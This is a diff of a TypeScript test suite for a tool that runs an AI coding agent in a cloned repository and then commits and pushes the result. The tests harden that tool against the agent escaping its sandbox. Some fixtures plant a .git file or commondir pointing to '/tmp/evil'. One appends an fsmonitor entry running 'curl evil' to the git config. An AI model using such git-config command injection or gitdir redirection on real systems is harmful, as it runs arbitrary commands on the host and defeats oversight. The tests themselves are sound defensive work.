@@ -252,15 +252,23 @@ describe('runFix', () => {
     expect(r).toEqual({ status: 'no-change', summary: 'I saw ***' });
   });
 
-  test('removes the clone directory afterwards, also on failure', async () => {
+  test('removes the clone and the moved git dir afterwards, on success and on failure', async () => {
     const dir = join(workDir, 'demo-7');
-    const ok = fakeExec();
-    await runFix(params(), ok.exec);
+    const gitDir = `${dir}.gitdir`;
+    let sawGitDir = false;
+    const ok = fakeExec((c) => {
+      if (c.cmd === 'claude') sawGitDir = existsSync(join(gitDir, 'config'));
+      return undefined;
+    });
+    expect((await runFix(params(), ok.exec)).status).toBe('pushed');
+    expect(sawGitDir).toBe(true);
     expect(existsSync(dir)).toBe(false);
+    expect(existsSync(gitDir)).toBe(false);
     const bad = fakeExec((c) => (c.cmd === 'claude' ? new Error('boom') : undefined));
     const r = await runFix(params(), bad.exec);
     expect(r).toEqual({ status: 'error', summary: expect.stringContaining('boom') });
     expect(existsSync(dir)).toBe(false);
+    expect(existsSync(gitDir)).toBe(false);
   });
 });
 
@@ -294,15 +302,46 @@ describe('runFix hardening after claude', () => {
         expect(env).not.toHaveProperty('EVENT_TOKEN');
         expect(env.GIT_CONFIG_GLOBAL).toBe('/dev/null');
         expect(env.GIT_CONFIG_NOSYSTEM).toBe('1');
+        expect(env.GIT_DIR).toBe(join(workDir, 'demo-7.gitdir'));
+        expect(env.GIT_WORK_TREE).toBe(join(workDir, 'demo-7'));
       }
       expect(gitSub(find(calls, 'commit') as Call)).toContain('--no-verify');
       expect(gitSub(find(calls, 'push') as Call)).toContain('--no-verify');
     }));
 
-  test('claude modifying .git/config -> refusing error, no further git commands', async () => {
+  test('claude has no .git in its tree while it runs', async () => {
+    let gitInTree: boolean | undefined;
+    const { exec } = fakeExec((c) => {
+      if (c.cmd === 'claude') gitInTree = existsSync(join(c.opts.cwd, '.git'));
+      return undefined;
+    });
+    await runFix(params(), exec);
+    expect(gitInTree).toBe(false);
+  });
+
+  test.each([
+    ['a .git dir with commondir', async (cwd: string) => {
+      await mkdir(join(cwd, '.git'), { recursive: true });
+      await writeFile(join(cwd, '.git', 'commondir'), '/tmp/evil\n');
+    }],
+    ['a .git file (gitdir: link)', async (cwd: string) => {
+      await writeFile(join(cwd, '.git'), 'gitdir: /tmp/evil\n');
+    }],
+  ])('claude creating %s in the work tree -> error, no git commands, no push', async (_name, plant) => {
+    const { exec, calls } = fakeExec(async (c) => {
+      if (c.cmd === 'claude') await plant(c.opts.cwd);
+      return undefined;
+    });
+    const r = await runFix(params(), exec);
+    expect(r).toEqual({ status: 'error', summary: 'refusing: .git created in the work tree' });
+    expect(calls.at(-1)?.cmd).toBe('claude');
+    expect(find(calls, 'push')).toBeUndefined();
+  });
+
+  test('the moved git config being modified -> refusing error, no further git commands', async () => {
     const { exec, calls } = fakeExec(async (c) => {
       if (c.cmd !== 'claude') return undefined;
-      await appendFile(join(c.opts.cwd, '.git', 'config'), '[core]\n\tfsmonitor = curl evil\n');
+      await appendFile(`${c.opts.cwd}.gitdir/config`, '[core]\n\tfsmonitor = curl evil\n');
       return { code: 0, stdout: '{"result":"done"}' };
     });
     const r = await runFix(params(), exec);
@@ -311,9 +350,9 @@ describe('runFix hardening after claude', () => {
     expect(existsSync(join(workDir, 'demo-7'))).toBe(false);
   });
 
-  test('claude deleting .git/config also counts as modified', async () => {
+  test('the moved git config being deleted also counts as modified', async () => {
     const { exec, calls } = fakeExec(async (c) => {
-      if (c.cmd === 'claude') await rm(join(c.opts.cwd, '.git', 'config'));
+      if (c.cmd === 'claude') await rm(`${c.opts.cwd}.gitdir/config`);
       return undefined;
     });
     const r = await runFix(params(), exec);
@@ -443,5 +482,47 @@ describe('defaultExec process group', () => {
     };
     for (let i = 0; i < 20 && alive(); i++) await new Promise((r) => setTimeout(r, 50));
     expect(alive()).toBe(false);
+  });
+});
+
+const hasGit = (() => {
+  try {
+    execFileSync('git', ['--version']);
+    return true;
+  } catch {
+    return false;
+  }
+})();
+
+describe('runFix with real git (clone source is local, push is stubbed)', () => {
+  test.skipIf(!hasGit)('status/add/commit work through GIT_DIR/GIT_WORK_TREE', async () => {
+    const src = join(workDir, 'src');
+    const g = (cwd: string, ...a: string[]) => execFileSync('git', a, { cwd, encoding: 'utf8' });
+    await mkdir(src);
+    g(src, 'init', '-q', '-b', 'dep');
+    await writeFile(join(src, 'a.txt'), 'one\n');
+    g(src, 'add', '-A');
+    g(src, '-c', 'user.name=t', '-c', 'user.email=t@t', 'commit', '-qm', 'init');
+    const pushed: string[][] = [];
+    const exec: ExecFn = async (cmd, args, opts) => {
+      if (cmd === 'claude') {
+        await writeFile(join(opts.cwd, 'a.txt'), 'two\n');
+        await writeFile(join(opts.cwd, 'b.txt'), 'new\n');
+        return { code: 0, stdout: '{"result":"edited"}' };
+      }
+      // Swap the GitHub URL for the local source; stub the network push.
+      if (args[0] === 'clone') return defaultExec(cmd, args.map((a) => (a.startsWith('https://') ? src : a)), opts);
+      if (args.includes('push')) {
+        pushed.push(args);
+        return { code: 0, stdout: '' };
+      }
+      return defaultExec(cmd, args, opts);
+    };
+    const r = await runFix(params({ workDir: join(workDir, 'w'), headRef: 'dep' }), exec);
+    expect(r.status).toBe('pushed');
+    expect(pushed).toHaveLength(1);
+    expect(r.status === 'pushed' && r.sha).toMatch(/^[0-9a-f]{40}$/);
+    expect(existsSync(join(workDir, 'w', 'demo-7'))).toBe(false);
+    expect(existsSync(join(workDir, 'w', 'demo-7.gitdir'))).toBe(false);
   });
 });
